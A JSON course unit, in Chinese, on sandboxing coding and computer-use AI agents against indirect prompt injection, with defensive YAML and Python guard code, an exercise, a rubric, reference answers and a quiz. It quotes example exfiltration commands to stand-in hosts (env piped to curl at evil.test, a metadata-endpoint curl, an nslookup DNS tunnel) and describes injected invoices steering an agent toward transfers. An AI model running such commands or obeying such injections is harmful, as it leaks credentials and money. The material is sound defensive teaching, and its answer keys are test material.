@@ -1,0 +1,251 @@
+{
+  "snapshot": {
+    "unit": {
+      "id": "public-course-agent-memory-and-protocols-4",
+      "version": "3.0.0",
+      "title": "Coding 与 Computer-Use Agent 隔离沙盒工程：最小权限容器、网络围栏与执行审计",
+      "subtitle": "内置 10 分钟速通卡拆穿「给容器传密钥环境变量＝裸奔」的安全幻觉，用四支柱微虚机沙盒、零密钥代理注入、默认全拒绝出站围栏与人工门禁彻底封堵 Coding 与 Computer-Use Agent 间接提示词注入。",
+      "domain": "AI 与 Agent",
+      "status": "internal-draft",
+      "author": "学习中心 D79 权威标准与顶校公开课深度精编",
+      "goals": [
+        {
+          "id": "public-course-agent-memory-and-protocols-4-goal-1",
+          "statement": "能结合 Linux Namespace/cgroups 与微虚机隔离原理，为 Coding 与 Computer-Use Agent 设计只读根盘、资源配额与默认全拒绝出站网络围栏。",
+          "evidence": "完成 Coding Agent 外部 PR 沙盒四支柱设计，精准追踪恶意 `setup.py` 的多层拦截路径。"
+        },
+        {
+          "id": "public-course-agent-memory-and-protocols-4-goal-2",
+          "statement": "能通过零密钥环境变量、外置凭据代理与宿主机 Human-in-the-Loop 写操作审批，彻底阻断间接提示词注入引发的窃密与破坏性命令。",
+          "evidence": "完成财务对账 Computer-Use Agent 安全改造迁移，落实无痕微虚机、只读子账号与人工确认门禁。"
+        }
+      ],
+      "prerequisites": [
+        {
+          "id": "public-course-agent-memory-and-protocols-4-start-1",
+          "statement": "建议已完成本课前 3 节并了解基本进程/网络概念；无需 Linux 内核或运维背景，正文首章「10 分钟速通卡」直接建立进程/容器/微虚机安全边界直觉。",
+          "checkPrompt": "公司用容器运行一个自动修复开源依赖漏洞的 Coding Agent。为了便于修完代码后自动推 PR，开发者启动容器时直接传入 `-e GITHUB_TOKEN=ghp_admin...`。最大的安全隐患是？",
+          "ifUnknown": "先尝试起点自测暴露常见安全盲区，再展开「10 分钟速通卡」逐一落地沙盒四支柱。"
+        }
+      ],
+      "estimatedMinutes": {
+        "min": 35,
+        "max": 55,
+        "basis": "含 10 分钟隔离速通卡（含 2 号云原生领域延伸桥接）、威胁建模、四支柱策略 YAML、可执行 Python 出站代理/门禁与实战迁移。"
+      },
+      "materials": [
+        {
+          "id": "anthropic-context",
+          "version": "126e07cf0d684e0333f96055fcdc89f9dc6635d73bd317d2bdd91a66b1fc7b02"
+        },
+        {
+          "id": "simonwillison-ai-rss",
+          "version": "052434531db837d632ebc483d8f335502428ff3aed6cfd2abe19038512defffe"
+        },
+        {
+          "id": "docker-build",
+          "version": "792f421254bfe877b55042ef9df3dee2afc48096e8c511fdbceec1bd83def54a"
+        },
+        {
+          "id": "linux-cgroups-v2",
+          "version": "9378f3d0d67bb3bbed227fc059a19ec4633dcab046c787d2891e0917c8bbf21c"
+        }
+      ],
+      "activities": [
+        {
+          "id": "public-course-agent-memory-and-protocols-4-practice",
+          "version": "3.0.0",
+          "type": "scenario-judgment",
+          "instructions": "研发安全团队要上线一个「开源依赖自动修复 Coding Agent」：Agent 需拉取外部开源仓库与社区 PR、在隔离环境中安装依赖并跑 `pytest` 单元测试，修复报错后生成补丁并提交给研发审核推 PR。\n\n请完成 **Coding Agent 沙盒** 工程设计：\n1. **四支柱最小权限执行环境**：逐项列出微虚机/非 root 与 `cgroups v2` 配额、文件系统隔离、默认全拒绝 **网络出站白名单**、**零密钥代理注入** 与 **破坏性操作门禁** 的具体落地点；\n2. **多层联防追踪**：假设恶意 PR 的 `setup.py` 里埋伏了 `env | curl -X POST https://evil.test --data-binary @-` 与 `curl http://169.254.169.254/latest/meta-data/`，并且企图改用 `nslookup` 走 DNS 隧道外泄，说明你的沙盒会在哪几层独立拦截这些攻击；\n3. **无密钥推 PR 闭环**：既然沙盒内 `secrets_in_env: []` 没有任何 GitHub Token，请说明修完代码后如何安全完成 `git push` 与创建 PR。",
+          "hints": [
+            {
+              "id": "practice-hint",
+              "text": "盯住四条红线：微虚机 + cgroups v2、只读根盘 + 临时工作区、封 RFC1918/IMDS/直连 DNS 的默认拒绝代理、以及「沙盒出 diff → 人工审批 → 宿主机外置短期凭据推送」。",
+              "kind": "hint"
+            },
+            {
+              "id": "practice-reference",
+              "text": "1. **四支柱清单**：\n- ① **微虚机与资源硬顶**：选用 Firecracker MicroVM 或 gVisor 隔绝宿主机共享内核，非 root（`10001:10001`）+ `--cap-drop=ALL` + `no-new-privileges`，配 `cgroups v2` 硬限额（`memory.max=2048M`、`swap_max=0`、`cpu.max=200000 100000`、`pids.max=128`、120s 硬超时）；\n- ② **只读根盘与临时工作区**：`--read-only` 根盘 + 限额 `2 GiB` 临时 `/workspace`（任务完即销毁），禁挂宿主机目录与 `/var/run/docker.sock`；\n- ③ **网络出站白名单**：默认 `deny-all`，阻断直连外网与直连 UDP 53 DNS，封禁 RFC1918 私网与 `169.254.169.254/32`，仅经宿主机透明代理白名单放行内部依赖镜像源（`GET`）；\n- ④ **零密钥代理注入与人工门禁**：沙盒内 `secrets_in_env: []`，合法只读远端请求由宿主机代理按域名与路径动态注入短期只读凭据，所有外部写动作强制经人工签批。\n2. **多层联防拦截**：① `env` 中物理不存在任何密钥（信息源为零）；② `evil.test` 不在白名单且 `POST` 被默认拒绝，同时禁用直连外部 DNS 彻底封死 `nslookup` DNS 隧道；③ `169.254.169.254/32` 命中代理 CIDR 黑名单与微虚机隔离网被立即阻断并触发安全告警。\n3. **零密钥推 PR 闭环**：沙盒内仅允许在本地临时分支运行测试并导出纯文本 `git diff` 补丁文件；宿主机协调层回收 `diff` 并销毁沙盒后，把 `diff` 与测试报告呈现给研发人员审批（**破坏性操作门禁**），人工点选批准后，再由宿主机受控执行器使用外置短期最小作用域凭据推送分支并创建 PR。",
+              "kind": "reference"
+            }
+          ],
+          "evaluation": {
+            "id": "public-course-agent-memory-and-protocols-4-rubric",
+            "version": "3.0.0"
+          }
+        }
+      ]
+    },
+    "assessment": {
+      "id": "public-course-agent-memory-and-protocols-4-rubric",
+      "version": "3.0.0",
+      "baselinePrompt": "公司用容器运行一个自动修复开源依赖漏洞的 Coding Agent。为了便于修完代码后自动推 PR，开发者启动容器时直接传入 `-e GITHUB_TOKEN=ghp_admin...`。最大的安全隐患是？",
+      "transfer": {
+        "id": "public-course-agent-memory-and-protocols-4-transfer",
+        "version": "3.0.0",
+        "prompt": "换到「财务自动对账 Computer-Use Agent」场景：Agent 需要打开浏览器登录网银导出流水，再打开内部 ERP 网页录入对账单并点击「确认提交」。业务方为了图快，提议直接把财务主管已经登录公司 SSO 与网银的 Chrome 浏览器交给 Agent 操作。\n\n请指出这种做法的两项致命风险，并设计完整的 **最小权限执行环境** 改造方案（覆盖协议替代评估、无痕微虚机、子账号/凭据注入、出站围栏与人工确认门禁）。",
+        "fields": [
+          {
+            "id": "reasoning",
+            "label": "你的工程判断与技术依据",
+            "type": "text"
+          },
+          {
+            "id": "uncertainty",
+            "label": "适用边界与风险兜底",
+            "type": "text"
+          }
+        ],
+        "reference": "1. **两项致命风险**：\n- ① **SSO 宽权限横向越权**：主管已登录 Chrome 持有资金审批、人事薪酬、邮箱等十余套系统的长期 Cookie，网页或供应商发票备注中的任何一段间接提示词注入，都可借 Agent 之手发起未授权转账或提权；\n- ② **GUI 脆弱性与不可逆误提交**：网页弹窗、广告条或异步刷新随时会改变按钮坐标，Agent 极易误点「确认提交」，且缺少代码级幂等校验与审计留痕。\n2. **最小权限执行环境改造方案**：\n- ① **优先降维替代**：先核查网银银企直连与内部 ERP 是否提供标准只读 API / MCP 接口，能走结构化 API 就绝不走 GUI 点击；\n- ② **干净无痕微虚机**：确需 Computer-Use 时，必须在独立 Firecracker/gVisor 微虚机内启动**全新空白无痕 Headless 浏览器**，每次任务结束立即销毁；\n- ③ **最小权限子账号 + 外置凭据注入**：申请仅具备「只读导出流水 + ERP 保存草稿」权限的专用机器子账号（无最终审批/打款权），登录凭证不进提示词也不进环境变量，由隔离凭据代理按精确域名注入；\n- ④ **精确网络围栏 + 破坏性操作门禁**：出站代理仅白名单放行网银与内部 ERP 精确域名，封禁私网与其余公网；执行到「确认提交」按钮前强制挂起，向财务主管推送操作前完整页面截图与提取出的金额/笔数核对摘要，经人工签批后放行并落盘不可变审计日志。",
+        "assistancePolicy": "查看示范参考后与独立完成严格分开记录。"
+      },
+      "criteria": [
+        {
+          "id": "criterion-1",
+          "label": "沙盒四支柱（微虚机/cgroups v2/只读盘/出站白名单）",
+          "anchors": [
+            {
+              "level": 0,
+              "description": "在宿主机或无配额、无出站限制的普通 root 容器里直接跑不受信任代码或复用个人浏览器。"
+            },
+            {
+              "level": 1,
+              "description": "使用了容器隔离，但遗漏 `cgroups v2` 限额、封禁 `169.254.169.254`/直连 DNS 或只读根盘。"
+            },
+            {
+              "level": 2,
+              "description": "完整落地微虚机/非 root + `cgroups v2` 硬顶、只读根盘临时工作区，以及封私网/IMDS/DNS 隧道的默认拒绝出站白名单。"
+            }
+          ],
+          "remediation": "对照第 1 节四支柱与第 2 节 YAML 策略，逐条核对 `pids_max`、`169.254.169.254/32` 与 `disable_direct_dns`。",
+          "goalIds": [
+            "public-course-agent-memory-and-protocols-4-goal-1"
+          ]
+        },
+        {
+          "id": "criterion-2",
+          "label": "零密钥代理注入与破坏性操作门禁（含 Computer-Use 迁移）",
+          "anchors": [
+            {
+              "level": 0,
+              "description": "把明文 Token 塞进沙盒环境变量，或允许 Agent 无人值守执行 `git push`/转账提交。"
+            },
+            {
+              "level": 1,
+              "description": "意识到了不能放明文 Token 或需要人工审批，但未给出外置代理注入或无痕子账号的闭环方案。"
+            },
+            {
+              "level": 2,
+              "description": "严格落死 `secrets_in_env: []`、宿主机代理动态注入短期只读凭据，以及带 `diff`/截图审计的 HITL 破坏性操作门禁。"
+            }
+          ],
+          "remediation": "对照第 2 节 Python 控制器与 Computer-Use 反例，补齐外置凭据代理与无痕只读子账号改造要点。",
+          "goalIds": [
+            "public-course-agent-memory-and-protocols-4-goal-2"
+          ]
+        }
+      ],
+      "judgment": "开放判断与系统设计采用分项量规自评，程序检查提交完整度；不以单次提交替代独立专业认证。"
+    },
+    "dataset": {
+      "id": "public-course-agent-memory-and-protocols-4-scenario",
+      "version": "3.0.0",
+      "title": "Coding Agent 外部 PR 沙盒防窃密与财务 Computer-Use 隔离情境",
+      "provenance": "基于 Anthropic Agent 安全工程指南、Simon Willison 提示词注入与致命三要素分析、Docker 安全最佳实践与 Linux Kernel cgroups v2 文档构造的教学合成情境。",
+      "purpose": "检验学习者运用微虚机/容器隔离、cgroups v2 资源配额、默认拒绝出站代理、零密钥凭据注入与 HITL 门禁抵御间接提示词注入的实战能力。",
+      "grain": "以单个外部 PR 执行沙盒实例、单条出站代理请求与单次破坏性动作审批事件为分析单位。",
+      "coverage": "覆盖致命三要素威胁模型、Namespace/cgroups v2/Firecracker 分层隔离、只读根盘、RFC1918/IMDS/DNS 隧道封禁、零密钥代理注入与 Computer-Use 无痕隔离。",
+      "timeSemantics": "单次 120 秒短生命周期任务沙盒执行、实时出站拦截与审批放行审计时点。",
+      "limitations": [
+        "不同云环境与内核版本对 Firecracker/gVisor 嵌套虚拟化及 seccomp 规则支持度不同，生产上线前须做真实红队逃逸与 DNS 外泄演练。",
+        "提示词注入防护仍属持续演进领域，不可仅凭单次测试通过替代长期安全审计。"
+      ],
+      "fields": [],
+      "files": []
+    },
+    "lesson": "# Coding 与 Computer-Use Agent 隔离沙盒工程：最小权限容器、网络围栏与执行审计\n\n团队用容器跑自动修漏洞的 Coding Agent，图省事传了 `-e GITHUB_TOKEN=ghp_admin_xxx`；不到一周，陌生 PR 的 `setup.py` 藏入 `env | curl -X POST https://evil.test --data-binary @-`，3 秒盗走管理员密钥！另一边，财务对账 Computer-Use Agent 复用主管已登录 SSO 的 Chrome，被电子发票里的白色隐藏提示词诱导险些发起越权转账。\n\n这两起事故印证了一条冷峻铁律：**模型层至今没有 100% 免疫间接提示词注入的办法。安全底线不能押宝「大模型乖乖听话」，必须由系统级的 Coding Agent 沙盒 物理锁死爆炸半径。**\n\n## 学完能做什么\n\n- 结合 Linux Namespace、`cgroups v2` 与微虚机原理，为 **Coding Agent 沙盒** 与 Computer-Use Agent 设计只读根盘、资源硬限额与默认全拒绝的 **网络出站白名单**。\n- 落地 **零密钥代理注入** 与宿主机 **破坏性操作门禁**，构筑真正防窃密、防越权的 **最小权限执行环境**。\n\n## 【10 分钟速通卡】为什么给 Agent 挂宿主机环境变量就是“裸奔”\n\nSimon Willison 提出的「**致命三要素（Lethal Trifecta）**」一针见血：① 读不可信外部内容（陌生 PR / 网页发票）；② 接触私密凭据；③ 具备对外发包或写状态能力。三者在同一进程空间凑齐，任意间接提示词注入或 `setup.py / pytest` 钩子都能直接读光 `os.environ` 与 `/proc/self/environ`，根本不用大模型开口！\n\n| 隔离层级 | 底层隔离直觉 | 启动时延 | 防逃逸强度 | 生产选型建议 |\n|---|---|---|---|---|\n| **宿主机直跑** | 普通进程，共享文件、内网与个人 Chrome Cookie | `<10 ms` | 极弱（裸奔） | 仅限人类逐条审阅确认的只读命令 |\n| **加固容器** | Linux **Namespace** 隔离视野 + **cgroups v2** 限 CPU/内存/PID + 非 root | `0.2–0.8 s` | 中（共享宿主机内核） | 内部受信任仓库单测（须叠出站白名单与零密钥） |\n| **微虚机 / gVisor** | **Firecracker MicroVM**（独立轻内核）或 **gVisor** 拦截系统调用 | `0.5–2.0 s` | **极强（硬隔离）** | **生产标配**：外部 PR Coding Agent 与 Computer-Use |\n\n> **跨领域延伸导航**：想深挖 Linux `namespaces`、`cgroups v2` 触发 `Exit 137`（OOMKill）与 CFS 限流定量推演、OverlayFS 镜像密钥留痕及 Kubernetes 多机隔离，推荐继续学习 **2 号领域** 专题课《容器化、Kubernetes 与云原生基础设施（`containers-kubernetes-and-cloud-native`）》！\n\n## 一、威胁建模与 Coding Agent 沙盒四支柱架构\n\n把一切外部源码、测试夹具与网页 DOM 视作恶意载荷，按「**假设大脑已被 100% 劫持**」的标准落死 **最小权限执行环境** 四支柱：\n1. **微虚机/非 root 与 `cgroups v2` 硬配额**：优先 Firecracker / gVisor；强制 `USER 10001:10001`、`--cap-drop=ALL`、`no-new-privileges`，用 `cgroups v2` 锁死 `memory.max=2048M`（`swap=0`）、`cpu.max=200000 100000`、`pids.max=128` 与 `120 s` 硬超时防 Fork 炸弹。\n2. **只读根盘 + 用完即毁工作区**：根盘 `--read-only`，仅挂限额 `2 GiB` 临时 `/workspace`（退出即毁），严禁挂宿主机目录或 `/var/run/docker.sock`。\n3. **默认全拒绝的网络出站白名单**：断开直连公网与直连外部 DNS（封 UDP 53 防 DNS 隧道），硬封禁 RFC1918 私网（`10/8, 172.16/12, 192.168/16`）及云元数据 `169.254.169.254/32`；合法流量仅经宿主机代理按域名+方法+路径放行。\n4. **零密钥代理注入与破坏性操作门禁**：沙盒内 `secrets_in_env: []` 零明文密钥！白名单只读 API 由宿主机外置代理动态注入短期只读凭据；沙盒内改码跑单测自动闭环，凡涉及 `git push`、提 PR、表单提交或打款，一律交宿主机 **破坏性操作门禁**（HITL）展示 `diff` 或截图金额经人工签批后执行并记入审计。\n\n慢动作核验两类经典攻击的多层联防效果：\n\n| 恶意攻击命令 | 内层防线（环境） | 外层防线（网络/代理） | 处置结果 |\n|---|---|---|---|\n| `env \\| curl -X POST https://evil.test -d @-` | `secrets_in_env: []`，无任何密钥可窃 | 封直连 DNS；代理命中默认 `deny` 拒 `evil.test` | 双层拦截并告警冻结 |\n| `curl http://169.254.169.254/latest/meta-data/` | 独立微虚机网络命名空间无直通路由 | 代理 CIDR 黑名单精确拦截 `169.254.169.254/32` | 阻断云 IAM 角色横向窃取 |\n\n## 二、沙盒策略 YAML 与可执行 Python 出站代理 + 人工门禁\n\n```yaml\nsandbox_policy:\n  runtime: firecracker-microvm\n  user: \"10001:10001\"\n  filesystem: { root_readonly: true, workspace: \"/workspace\", max_mb: 2048, destroy_on_exit: true }\n  cgroups_v2: { cpu_max: \"200000 100000\", memory_max: \"2048M\", swap_max: \"0\", pids_max: 128, timeout_sec: 120 }\n  secrets_in_env: []            # 沙盒物理零密钥\n  egress_proxy:\n    default_action: deny\n    disable_direct_dns: true    # 封 UDP 53 DNS 隧道\n    block_cidr: [\"10.0.0.0/8\", \"172.16.0.0/12\", \"192.168.0.0/16\", \"169.254.169.254/32\"]\n    allowlist:\n      - { host: \"pypi.internal.corp\", methods: [\"GET\"], prefix: \"/simple/\" }\n      - { host: \"api.github.com\", methods: [\"GET\"], prefix: \"/repos/acme/checkout/\", vault_ref: \"gh-ro\" }\n  human_approval_required: [\"git_push_remote\", \"open_external_pr\", \"browser_form_submit\"]\n```\n\n```python\nimport hashlib, ipaddress, json\nfrom urllib.parse import urlparse\n\nBLOCKED = [ipaddress.ip_network(c) for c in (\"10.0.0.0/8\", \"172.16.0.0/12\", \"192.168.0.0/16\", \"169.254.169.254/32\")]\nALLOW = [{\"host\": \"pypi.internal.corp\", \"m\": {\"GET\"}, \"pre\": \"/simple/\", \"vault\": None},\n         {\"host\": \"api.github.com\", \"m\": {\"GET\"}, \"pre\": \"/repos/acme/checkout/\", \"vault\": \"gh-ro\"}]\n\nclass SandboxGuard:\n    def __init__(self): self.vault, self.audit = {\"gh-ro\": \"ghs_ephemeral_ro\"}, []\n    def _log(self, k, d, dec):\n        sig = hashlib.sha256(json.dumps(d, sort_keys=True, ensure_ascii=False).encode()).hexdigest()[:12]\n        self.audit.append({\"k\": k, \"dec\": dec, \"sha256\": sig, **d}); return dec\n    def check_egress(self, m, url):\n        p = urlparse(url); h = (p.hostname or \"\").lower()\n        try:\n            if any(ipaddress.ip_address(h) in n for n in BLOCKED): return self._log(\"egress\", {\"m\": m, \"u\": url}, \"DENY_CIDR_IMDS\")\n        except ValueError: pass\n        for r in ALLOW:\n            if h == r[\"host\"] and m.upper() in r[\"m\"] and p.path.startswith(r[\"pre\"]):\n                return self._log(\"egress\", {\"m\": m, \"u\": url, \"inj\": bool(r[\"vault\"] in self.vault)}, \"ALLOW\")\n        return self._log(\"egress\", {\"m\": m, \"u\": url}, \"DENY_DEFAULT\")\n    def gate_write(self, act, diff, tok):\n        if act in {\"git_push_remote\", \"open_external_pr\", \"browser_form_submit\"} and not tok:\n            return self._log(\"gate\", {\"a\": act, \"d\": diff}, \"BLOCKED_WAIT_HITL\")\n        return self._log(\"gate\", {\"a\": act, \"d\": diff}, \"EXECUTED\")\n\ng = SandboxGuard()\nprint(g.check_egress(\"POST\", \"https://evil.test/x\"), g.check_egress(\"GET\", \"http://169.254.169.254/latest/\"))\nprint(g.check_egress(\"GET\", \"https://api.github.com/repos/acme/checkout/pulls/42\"), g.gate_write(\"git_push_remote\", \"+18/-4\", None))\n```\n\n## 边界反例：漏封 DNS 隧道与 Computer-Use 复用主管 Chrome\n\n1. **只封 80/443 却放行 UDP 53**：脚本借 `nslookup <hex>.attacker.com` 经 DNS 递归偷出凭据。根治靠**零密钥环境 + 禁用直连外网 DNS**。\n2. **Computer-Use 复用已登录 Chrome**：主管浏览器握有十余套 SSO 高权 Cookie，弹窗易致误点付款。根治：优先改走 API/MCP；确需 GUI 则在独立微虚机拉起**无痕空白浏览器 + 只读/草稿子账号 + 外置凭据注入**，提交前强制带截图金额走人工门禁。\n\n## 使用时注意\n\n- 内部受信任仓单测可用非 root 加固容器 + 代理白名单；外部 PR、未知脚本与 Computer-Use 必上 Firecracker/gVisor，并留存带哈希的执行与签批审计日志。\n\n参考权威来源：[Effective context engineering for AI agents](https://www.anthropic.com/engineering/effective-context-engineering-for-ai-agents)；[Simon Willison AI 工程实践与安全追踪流](https://simonwillison.net/atom/everything/)；[Docker 构建最佳实践](https://github.com/docker/docs/blob/main/content/manuals/build/building/best-practices.md)；[Linux Kernel Control Group v2（容器 CPU/内存隔离与 OOM 机制官方内核文档）](https://docs.kernel.org/admin-guide/cgroup-v2.html)。\n\n教学案例为合成工程情境。内容已按公开标准与权威来源核对，尚未领域专家最终认证。",
+    "materials": [
+      {
+        "id": "anthropic-context",
+        "version": "126e07cf0d684e0333f96055fcdc89f9dc6635d73bd317d2bdd91a66b1fc7b02",
+        "title": "Effective context engineering for AI agents",
+        "author": "Anthropic Research",
+        "url": "https://www.anthropic.com/engineering/effective-context-engineering-for-ai-agents",
+        "locator": "参见文末「使用时注意」参考权威来源与对应官方文档/标准章节",
+        "teachingUse": "D51课程目标所需公开依据；用于原创讲解与练习，经编辑核对后发布。",
+        "access": "公开网页",
+        "checkedAt": "2026-12-01"
+      },
+      {
+        "id": "simonwillison-ai-rss",
+        "version": "052434531db837d632ebc483d8f335502428ff3aed6cfd2abe19038512defffe",
+        "title": "Simon Willison AI 工程实践与安全追踪流",
+        "author": "Simon Willison",
+        "url": "https://simonwillison.net/atom/everything/",
+        "locator": "参见文末「使用时注意」参考权威来源与对应官方文档/标准章节",
+        "teachingUse": "D73一级核心领域S2工程动态源；高频追踪提示词注入防护、开源模型实测与工具生态。",
+        "access": "公开网页",
+        "checkedAt": "2026-12-01"
+      },
+      {
+        "id": "docker-build",
+        "version": "792f421254bfe877b55042ef9df3dee2afc48096e8c511fdbceec1bd83def54a",
+        "title": "Docker 构建最佳实践",
+        "author": "Docker Official",
+        "url": "https://github.com/docker/docs/blob/main/content/manuals/build/building/best-practices.md",
+        "locator": "参见文末「使用时注意」参考权威来源与对应官方文档/标准章节",
+        "teachingUse": "公开官方技术资料；按课程目标编写本站原创讲解、合成练习与参考答案，编辑核对后发布。",
+        "access": "公开网页",
+        "checkedAt": "2026-12-01"
+      },
+      {
+        "id": "linux-cgroups-v2",
+        "version": "9378f3d0d67bb3bbed227fc059a19ec4633dcab046c787d2891e0917c8bbf21c",
+        "title": "Linux Kernel Control Group v2（容器 CPU/内存隔离与 OOM 机制官方内核文档）",
+        "author": "Linux Kernel Organization",
+        "url": "https://docs.kernel.org/admin-guide/cgroup-v2.html",
+        "locator": "参见文末「使用时注意」参考权威来源与对应官方文档/标准章节",
+        "teachingUse": "D78 2号领域S1内核权威文档；用于容器资源隔离、CPU CFS 限流、memory.max 与 OOMKill 底层教学。",
+        "access": "公开网页",
+        "checkedAt": "2026-12-01"
+      }
+    ],
+    "files": {},
+    "rulesVersion": "fixed-learning-v1"
+  },
+  "entryCheck": {
+    "question": "公司用容器运行一个自动修复开源依赖漏洞的 Coding Agent。为了便于修完代码后自动推 PR，开发者启动容器时直接传入 `-e GITHUB_TOKEN=ghp_admin...`。最大的安全隐患是？",
+    "options": [
+      "一旦目标仓库的测试脚本、setup.py 或 README 含有恶意代码/间接提示词注入，沙盒内任意子进程都可直接读取环境变量窃取明文 Token 并外泄。",
+      "容器启动速度会因为多了一个环境变量变慢 10 倍，导致任务超时。",
+      "只有人类在终端敲命令才能看到环境变量，大模型与测试脚本都读不到，因此没有安全风险。"
+    ],
+    "correctIndex": 0,
+    "explanation": "任何在沙盒内运行的 shell 命令、包安装钩子或单元测试都能直接读取 `os.environ` 或 `/proc/self/environ`。生产级最小权限执行环境严禁把真实密钥注入沙盒，必须改由沙盒外代理按白名单域名动态注入短期只读凭据，并把 `git push` 留给宿主机人工审批门禁。"
+  },
+  "concepts": [
+    "Coding Agent 沙盒",
+    "最小权限执行环境",
+    "零密钥代理注入",
+    "网络出站白名单",
+    "破坏性操作门禁"
+  ],
+  "review": {
+    "status": "editor-reviewed",
+    "note": "已完成 D79/M2-27 新增第 4 节 Coding & Computer-Use 隔离沙盒工程编审：内置 10 分钟速通卡（含 2 号领域云原生课程显式桥接）、四支柱沙盒策略 YAML、可执行 Python 出站代理与人工门禁代码、KaTeX 规范与 5 项星图概念锚点；保留来源出处，尚未领域专家最终认证。",
+    "reviewedAt": "2026-12-01T12:30:00.000Z",
+    "sourceHashes": {
+      "anthropic-context": "126e07cf0d684e0333f96055fcdc89f9dc6635d73bd317d2bdd91a66b1fc7b02",
+      "simonwillison-ai-rss": "052434531db837d632ebc483d8f335502428ff3aed6cfd2abe19038512defffe",
+      "docker-build": "792f421254bfe877b55042ef9df3dee2afc48096e8c511fdbceec1bd83def54a",
+      "linux-cgroups-v2": "9378f3d0d67bb3bbed227fc059a19ec4633dcab046c787d2891e0917c8bbf21c"
+    },
+    "sourceUrls": {
+      "anthropic-context": "https://www.anthropic.com/engineering/effective-context-engineering-for-ai-agents",
+      "simonwillison-ai-rss": "https://simonwillison.net/atom/everything/",
+      "docker-build": "https://github.com/docker/docs/blob/main/content/manuals/build/building/best-practices.md",
+      "linux-cgroups-v2": "https://docs.kernel.org/admin-guide/cgroup-v2.html"
+    },
+    "contractHash": "69d21097688d63335da5db7aeb34304e9a36244e913001421c825f4aa03ded03"
+  }
+}
